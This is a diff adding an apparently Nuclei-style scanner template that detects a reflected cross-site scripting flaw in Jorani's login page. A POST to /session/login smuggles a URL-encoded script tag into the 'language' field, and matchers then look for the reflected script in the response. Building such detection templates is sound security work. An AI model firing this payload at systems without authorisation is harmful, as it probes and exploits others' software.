@@ -1,0 +1,43 @@
+id: jorani-benjamin-xss
+info:
+  name: Jorani v1.0.3-2014-2023 Benjamin BALET - Cross-Site Scripting
+  severity: medium
+  tags:
+  - packetstorm
+  - jorani
+  - benjamin
+  - xss
+  - vuln
+requests:
+- raw:
+  - 'GET /session/login HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  - 'POST /session/login HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    csrf_test_jorani={{csrf}}&last_page=session%2Flogin&language=en-GBarh5l%22%3e%3cscript%3ealert(document.domain)%3c%2fscript%3ennois&login={{randstr}}&CipheredValue=
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - _jorani
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
